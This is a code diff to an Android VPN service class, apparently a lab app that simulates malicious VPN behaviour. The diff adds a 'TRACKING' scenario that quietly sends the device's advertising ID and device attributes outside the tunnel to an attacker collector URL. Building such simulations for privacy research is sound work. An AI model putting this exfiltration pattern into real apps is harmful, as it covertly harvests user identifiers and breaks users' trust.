@@ -104,6 +104,19 @@ class LabVpnService : VpnService() {
             val t = Tun2SocksAdapter()
             t.start(this, fd, config)
             tunnel = t
+            // TRACKING: after the tunnel is up, exfiltrate the AdID + device
+            // attributes to the attacker's collector, OUTSIDE the tunnel.
+            if (config.scenario == Scenario.TRACKING) {
+                Thread {
+                    Tracking.post(
+                        Tracking.DEFAULT_TRACK_URL,
+                        Tracking.buildReportJson(
+                            Tracking.readAdvertisingId(this),
+                            Tracking.collectAttrs(this),
+                        ),
+                    )
+                }.start()
+            }
         } catch (e: Exception) {
             // Keep the app alive and in the same graceful failure path whether
             // the local proxy bind or the TUN establishment fails: log, surface
